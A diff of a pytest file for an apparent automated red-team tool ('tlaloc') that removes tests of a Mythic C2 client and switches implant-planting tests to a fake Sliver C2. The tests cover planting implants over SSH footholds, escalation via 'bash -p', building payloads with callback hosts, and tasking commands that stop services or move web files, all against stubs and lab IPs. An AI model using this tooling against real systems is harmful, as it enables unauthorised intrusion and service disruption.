@@ -1,4 +1,3 @@
-import base64
 import json
 import shutil
 from pathlib import Path
@@ -6,160 +5,10 @@ from pathlib import Path
 import pytest
 
 from tests.helpers import FakeSSH, base_cfg, make_ctx
-from tlaloc.c2 import FakeMythic
+from tlaloc.c2 import FakeSliver
 from tlaloc.c2.implant import (WINDOWS_LAUNCHERS, WINDOWS_MECHANISMS,
                                Planter, load_manifest, payload_file)
-from tlaloc.c2.mythic import MythicClient, _epoch
 from tlaloc.errors import C2Error
-
-
-class Seq(list):
-    pass
-
-
-class StubHTTP:
-    def __init__(self, routes):
-        self.routes = routes
-        self.calls = []
-
-    def __call__(self, method, path, body, timeout):
-        self.calls.append({"method": method, "path": path, "body": body})
-        for (route_method, prefix), response in self.routes.items():
-            if route_method == method and path.startswith(prefix):
-                if isinstance(response, Seq):
-                    return response.pop(0)
-                return response
-        raise C2Error(f"unrouted {method} {path}")
-
-
-# Routes by a marker in the query text.
-class StubGQL:
-    def __init__(self, routes):
-        self.routes = routes
-        self.calls = []
-
-    def __call__(self, query, variables):
-        self.calls.append({"query": query, "variables": variables})
-        for marker, response in self.routes.items():
-            if marker in query:
-                if isinstance(response, Seq):
-                    return response.pop(0)
-                return response
-        raise C2Error(f"unrouted query: {query[:80]}")
-
-
-def c2_cfg(**over):
-    cfg = base_cfg(c2={"enabled": True, "base_url": "https://mythic.example",
-                       "username": "tlaloc", "operation": "comp-x",
-                       "verify_tls": False, "callback_max_age_sec": 120})
-    cfg["c2"].update(over)
-    return cfg
-
-
-def test_epoch_parses_mythic_timestamps():
-    assert _epoch("2026-10-16T02:00:00Z") == _epoch("2026-10-16T02:00:00+00:00")
-    assert _epoch(1770000000) == 1770000000.0
-    assert _epoch(None) is None and _epoch("nonsense") is None
-
-
-def test_callbacks_map_description_to_box_and_keep_freshness():
-    now = 1792116000.0
-    graphql = StubGQL({"callback(": {"callback": [
-        {"id": 7, "display_id": 7, "description": "web01-1", "host": "192.168.1.10",
-         "user": "ubuntu", "last_checkin": "2026-10-16T01:59:30Z",
-         "payload": {"payloadtype": {"name": "poseidon"}}},
-        {"id": 8, "display_id": 8, "description": "db01-1", "host": "192.168.1.11",
-         "user": "ubuntu", "last_checkin": "2026-10-16T01:00:00Z",
-         "payload": {"payloadtype": {"name": "poseidon"}}},
-    ]}})
-    client = MythicClient(c2_cfg(), graphql=graphql, now=lambda: now)
-    callbacks = client.callbacks()
-    assert set(callbacks) == {"web01-1", "db01-1"}
-    assert callbacks["web01-1"]["agent"] == "poseidon"
-    fresh = client.fresh_callbacks()
-    assert "web01-1" in fresh and "db01-1" not in fresh
-
-
-def test_callback_row_without_a_timestamp_is_not_fresh():
-    now = 1770000000.0
-    graphql = StubGQL({"callback(": {"callback": [
-        {"id": 1, "description": "web01-1", "last_checkin": None,
-         "payload": {"payloadtype": {"name": "poseidon"}}}]}})
-    client = MythicClient(c2_cfg(), graphql=graphql, now=lambda: now)
-    assert client.callbacks()["web01-1"]["stale"] is True
-    assert client.fresh_callbacks() == {}
-
-
-def test_tasking_creates_and_polls_a_task():
-    graphql = StubGQL({
-        "callback(": {"callback": [
-            {"id": 42, "description": "web01-1", "last_checkin": "2026-10-16T01:59:30Z"}]},
-        "createTask": {"createTask": {"status": "success", "error": "", "id": 900,
-                                      "display_id": 900}},
-        "query Task": Seq([
-            {"task": [{"id": 900, "status": "submitted", "completed": False}],
-             "response": []},
-            {"task": [{"id": 900, "status": "completed", "completed": True}],
-             "response": [{"response_text": base64.b64encode(b"nginx stopped").decode()}]}]),
-    })
-    client = MythicClient(c2_cfg(), graphql=graphql, now=lambda: 1770000000.0)
-    outcome = client.task("web01-1", "systemctl stop nginx", timeout=5,
-                          poll_interval=0)
-    assert outcome["ok"] is True and outcome["output"] == "nginx stopped"
-    created = [c for c in graphql.calls if "createTask" in c["query"]][0]
-    assert created["variables"] == {
-        "callback_id": 42, "command": "shell", "params": "systemctl stop nginx"}
-
-
-def test_a_windows_agent_task_wraps_the_script_in_the_powershell_command():
-    graphql = StubGQL({
-        "callback(": {"callback": [
-            {"id": 7, "description": "ad01-1", "last_checkin": "2026-10-16T01:59:30Z",
-             "payload": {"payloadtype": {"name": "apollo"}}}]},
-        "createTask": {"createTask": {"status": "success", "error": "", "id": 9}},
-        "query Task": {"task": [{"id": 9, "status": "completed", "completed": True}],
-                       "response": [{"response_text": base64.b64encode(b"Stopped").decode()}]},
-    })
-    client = MythicClient(c2_cfg(), graphql=graphql, now=lambda: 1770000000.0)
-    assert client.task("ad01-1", "(Get-Service 'NTDS').Status", poll_interval=0)["ok"] is True
-    created = [c for c in graphql.calls if "createTask" in c["query"]][0]
-    assert created["variables"]["command"] == "powershell"
-    assert created["variables"]["params"] == "(Get-Service 'NTDS').Status"
-
-
-def test_tasking_reports_a_missing_callback_instead_of_guessing():
-    graphql = StubGQL({"callback(": {"callback": []}})
-    client = MythicClient(c2_cfg(), graphql=graphql, now=lambda: 1770000000.0)
-    outcome = client.task("web01-1", "id")
-    assert outcome["ok"] is False and "no callback" in outcome["detail"]
-
-
-def test_a_failed_task_is_not_success():
-    graphql = StubGQL({
-        "callback(": {"callback": [{"id": 1, "description": "web01-1",
-                                    "last_checkin": "2026-10-16T01:59:30Z"}]},
-        "createTask": {"createTask": {"status": "success", "error": "", "id": 5}},
-        "query Task": {"task": [{"id": 5, "status": "error", "completed": True}],
-                       "response": [{"response_text": base64.b64encode(b"denied").decode()}]},
-    })
-    client = MythicClient(c2_cfg(), graphql=graphql)
-    outcome = client.task("web01-1", "id", timeout=1, poll_interval=0)
-    assert outcome["ok"] is False and outcome["detail"].startswith("task error")
-    assert outcome["output"] == "denied"
-
-
-def test_disabled_c2_refuses_to_task():
-    cfg = c2_cfg(enabled=False)
-    client = MythicClient(cfg, http=StubHTTP({}), now=lambda: 0.0)
-    with pytest.raises(C2Error):
-        client.task("web01-1", "id")
-
-
-def test_login_is_cached_on_the_client():
-    http = StubHTTP({("POST", "/auth"): {"access_token": "tok"}})
-    client = MythicClient(c2_cfg(), http=http, now=lambda: 0.0)
-    assert client.login() == "tok"
-    assert client._token == "tok"
 
 
 FIXTURE = Path(__file__).parent / "fixtures" / "comp-min"
@@ -197,7 +46,7 @@ def test_planter_installs_and_reports_the_callback(tmp_path):
     ssh.on("is-active", rc=0, out="active")
     ctx = make_ctx(tmp_path / "state", ssh=ssh)
     ctx.world.add_foothold("192.168.1.10", "ubuntu", "boxpw-1", "root")
-    ctx.c2 = FakeMythic({"web01-1": {"seen_at": ctx.now(), "agent": "poseidon",
+    ctx.c2 = FakeSliver({"web01-1": {"seen_at": ctx.now(), "agent": "poseidon",
                                      "external_id": "7"}})
     planter = Planter(ctx, comp_dir=tmp_path)
     info = planter.plant("192.168.1.10", "web01-1", wait_sec=0)
@@ -212,7 +61,7 @@ def test_planter_records_the_install_even_without_a_callback(tmp_path):
     ssh.on("is-active", rc=0, out="active")
     ctx = make_ctx(tmp_path / "state", ssh=ssh)
     ctx.world.add_foothold("192.168.1.10", "ubuntu", "boxpw-1", "root")
-    ctx.c2 = FakeMythic({})
+    ctx.c2 = FakeSliver({})
     planter = Planter(ctx, comp_dir=tmp_path)
     info = planter.plant("192.168.1.10", "web01-1", wait_sec=0)
     assert info["ok"] is True and info["callback_seen"] is False
@@ -225,7 +74,7 @@ def test_planter_uses_an_escape_label_and_never_sudo(tmp_path):
     ctx = make_ctx(tmp_path / "state", ssh=ssh, comp_dir=tmp_path)
     ctx.world.add_foothold("192.168.1.10", "ubuntu", "boxpw-1", "user")
     ctx.world.elevate_foothold("192.168.1.10", "escape:/usr/bin/bash -p -c")
-    ctx.c2 = FakeMythic({"web01-1": {"seen_at": ctx.now(), "agent": "poseidon"}})
+    ctx.c2 = FakeSliver({"web01-1": {"seen_at": ctx.now(), "agent": "poseidon"}})
     from tlaloc.effects import execute
     result = execute("implant_channel", {"ip": "192.168.1.10", "box_id": "web01-1"},
                      ctx)
@@ -281,7 +130,7 @@ def test_a_failed_install_step_names_the_label_and_path(tmp_path):
 def test_planter_refuses_without_a_manifest_entry(tmp_path):
     _manifest(tmp_path)
     ctx = make_ctx(tmp_path / "state")
-    ctx.c2 = FakeMythic({})
+    ctx.c2 = FakeSliver({})
     planter = Planter(ctx, comp_dir=tmp_path)
     info = planter.plant("192.168.1.11", "db01-1", wait_sec=0)
     assert info["ok"] is False and "manifest" in info["detail"]
@@ -294,7 +143,7 @@ def test_implant_channel_effect_needs_the_callback_to_succeed(tmp_path):
     # box_id is named explicitly: the manifest's keys are comp-prep's, not something the agent may guess
     ctx = make_ctx(tmp_path / "state", ssh=ssh, comp_dir=tmp_path)
     ctx.world.add_foothold("192.168.1.10", "ubuntu", "boxpw-1", "root")
-    ctx.c2 = FakeMythic({})
+    ctx.c2 = FakeSliver({})
     from tlaloc.effects import execute
     result = execute("implant_channel", {"ip": "192.168.1.10", "box_id": "web01-1"},
                      ctx)
@@ -325,7 +174,7 @@ def test_a_full_spread_reports_the_journal_of_every_silent_transport(tmp_path):
     ctx = make_ctx(tmp_path / "state", ssh=ssh, comp_dir=tmp_path)
     ctx.cfg["c2"]["implant_spread"] = "full"
     ctx.world.add_foothold("192.168.1.10", "ubuntu", "boxpw-1", "root")
-    ctx.c2 = FakeMythic({})
+    ctx.c2 = FakeSliver({})
     from tlaloc.effects import execute
     result = execute("implant_channel", {"ip": "192.168.1.10", "box_id": "web01-1"}, ctx)
     assert result.ok is False
@@ -335,7 +184,7 @@ def test_a_full_spread_reports_the_journal_of_every_silent_transport(tmp_path):
 def test_task_channel_attributes_an_impact_only_when_classified(tmp_path):
     ssh = FakeSSH()
     ctx = make_ctx(tmp_path / "state", ssh=ssh)
-    ctx.c2 = FakeMythic({"web01-1": {"seen_at": ctx.now(), "agent": "poseidon"}})
+    ctx.c2 = FakeSliver({"web01-1": {"seen_at": ctx.now(), "agent": "poseidon"}})
     from tlaloc.effects import execute
     result = execute("task_channel", {"ip": "192.168.1.10",
                                       "command": "systemctl stop nginx",
@@ -347,7 +196,7 @@ def test_task_channel_attributes_an_impact_only_when_classified(tmp_path):
 
 def test_task_channel_rejects_a_box_with_no_live_channel(tmp_path):
     ctx = make_ctx(tmp_path / "state")
-    ctx.c2 = FakeMythic({"web01-1": {"seen_at": ctx.now() - 9999, "agent": "poseidon"}})
+    ctx.c2 = FakeSliver({"web01-1": {"seen_at": ctx.now() - 9999, "agent": "poseidon"}})
     from tlaloc.effects import execute
     result = execute("task_channel", {"ip": "192.168.1.10", "command": "id"}, ctx)
     assert result.ok is False and "live callback" in result.detail
@@ -366,7 +215,7 @@ class StubDecider:
 
 def test_task_channel_records_the_undo_for_a_tasked_command(tmp_path):
     ctx = make_ctx(tmp_path / "state")
-    ctx.c2 = FakeMythic({"web01-1": {"seen_at": ctx.now(), "agent": "poseidon"}})
+    ctx.c2 = FakeSliver({"web01-1": {"seen_at": ctx.now(), "agent": "poseidon"}})
     from tlaloc.effects import execute
     result = execute("task_channel", {"ip": "192.168.1.10",
                                       "command": "mv /var/www/html/index.html /tmp/x"}, ctx)
@@ -380,7 +229,7 @@ def test_task_channel_records_the_undo_for_a_tasked_command(tmp_path):
 
 def test_task_channel_undo_names_the_service_it_took_down(tmp_path):
     ctx = make_ctx(tmp_path / "state")
-    ctx.c2 = FakeMythic({"web01-1": {"seen_at": ctx.now(), "agent": "poseidon"}})
+    ctx.c2 = FakeSliver({"web01-1": {"seen_at": ctx.now(), "agent": "poseidon"}})
     ctx.decider = StubDecider(intent="takedown")
     from tlaloc.effects import execute
     result = execute("task_channel", {"ip": "192.168.1.10",
@@ -393,7 +242,7 @@ def test_task_channel_undo_names_the_service_it_took_down(tmp_path):
 
 # ok=False with the box touched must still record — a record gated on proof would lose it
 def test_a_task_that_ran_but_failed_still_records_its_undo(tmp_path):
-    class FailingC2(FakeMythic):
+    class FailingC2(FakeSliver):
         def task(self, box_id, command, timeout=120):
             return {"ok": False, "detail": "task error", "output": "",
                     "task_id": 77}
@@ -407,80 +256,6 @@ def test_a_task_that_ran_but_failed_still_records_its_undo(tmp_path):
     assert result.ok is False
     table = ctx.world.restore_table()
     assert len(table) == 1 and table[0]["recipe"][0] == "systemctl start nginx.service"
-
-
-def test_build_payload_carries_the_callback_address():
-    graphql = StubGQL({"createPayload": {"createPayload": {
-        "status": "success", "error": "", "uuid": "uuid-1"}}})
-    client = MythicClient(c2_cfg(callback_host="http://172.31.2.1",
-                                 callback_port=8000), graphql=graphql)
-    entry = client.build_payload("web01-1", "linux", transport="http")
-    definition = json.loads(graphql.calls[0]["variables"]["payload"])
-    profile = definition["c2_profiles"][0]
-    assert profile["c2_profile"] == "http"
-    assert profile["c2_profile_parameters"] == {"callback_host": "http://172.31.2.1",
-                                                "callback_port": 8000}
-    assert entry["uuid"] == "uuid-1" and entry["callback"] == {"host": "http://172.31.2.1",
-                                                               "port": 8000}
-    assert definition["build_parameters"] == []
-    assert definition["selected_os"] == "Linux" and definition["commands"] == []
-
-
-# No configured callback = the profile's own value stays; nothing is invented (field absent, not empty).
-def test_build_payload_without_a_callback_keeps_the_profile_default():
-    graphql = StubGQL({"createPayload": {"createPayload": {
-        "status": "success", "error": "", "uuid": "uuid-2"}}})
-    client = MythicClient(c2_cfg(), graphql=graphql)
-    client.build_payload("web01-1", "windows")
-    definition = json.loads(graphql.calls[0]["variables"]["payload"])
-    profile = definition["c2_profiles"][0]
-    assert "c2_profile_parameters" not in profile
-    assert definition["payload_type"] == "apollo"
-    assert definition["selected_os"] == "Windows"
-    assert definition["commands"] == ["powershell", "shell"]
-
-
-def test_download_waits_for_the_build_and_writes_the_file(tmp_path):
-    graphql = StubGQL({"payload(where": Seq([
-        {"payload": [{"uuid": "u1", "build_phase": "building",
-                      "filemetum": {"agent_file_id": "f1"}}]},
-        {"payload": [{"uuid": "u1", "build_phase": "built",
-                      "filemetum": {"agent_file_id": "f1"}}]},
-    ])})
-    http = StubHTTP({("GET", "/direct/download/f1"): b"\x7fELF"})
-    client = MythicClient(c2_cfg(), graphql=graphql, http=http, now=lambda: 0.0)
-    path = tmp_path / "payload.bin"
-    client.download_payload("u1", path, timeout=30)
-    assert path.read_bytes() == b"\x7fELF"
-
-
-def test_a_success_phase_is_a_finished_build(tmp_path):
-    graphql = StubGQL({"payload(where": {"payload": [
-        {"uuid": "u1", "build_phase": "success",
-         "filemetum": {"agent_file_id": "f1"}}]}})
-    http = StubHTTP({("GET", "/direct/download/f1"): b"\x7fELF"})
-    client = MythicClient(c2_cfg(), graphql=graphql, http=http, now=lambda: 0.0)
-    path = tmp_path / "p.bin"
-    client.download_payload("u1", path)
-    assert path.read_bytes() == b"\x7fELF"
-
-
-def test_a_failed_build_is_not_a_download(tmp_path):
-    graphql = StubGQL({"payload(where": {"payload": [
-        {"uuid": "u1", "build_phase": "error", "build_message": "apt broke"}]}})
-    client = MythicClient(c2_cfg(), graphql=graphql, now=lambda: 0.0)
-    with pytest.raises(C2Error, match="apt broke"):
-        client.download_payload("u1", tmp_path / "p.bin")
-
-
-def test_an_empty_download_is_a_failure_not_an_artifact(tmp_path):
-    graphql = StubGQL({"payload(where": {"payload": [
-        {"uuid": "u1", "build_phase": "built",
-         "filemetum": {"agent_file_id": "f1"}}]}})
-    http = StubHTTP({("GET", "/direct/download/f1"): b""})
-    client = MythicClient(c2_cfg(), graphql=graphql, http=http, now=lambda: 0.0)
-    with pytest.raises(C2Error, match="0 bytes"):
-        client.download_payload("u1", tmp_path / "p.bin")
 
 
 def test_a_composite_manifest_key_is_found_by_box():
@@ -500,7 +275,7 @@ def test_the_plant_rides_the_escalated_foothold_when_sudo_is_broken(tmp_path):
     ctx = make_ctx(tmp_path / "state", ssh=ssh)
     ctx.world.add_foothold("192.168.1.10", "ubuntu", "boxpw-1", "user",
                            escalation="escape:/tmp/.x")
-    ctx.c2 = FakeMythic({})
+    ctx.c2 = FakeSliver({})
     planter = Planter(ctx, comp_dir=tmp_path)
     info = planter.plant("192.168.1.10", "web01-1", wait_sec=0)
     assert info["ok"] is True
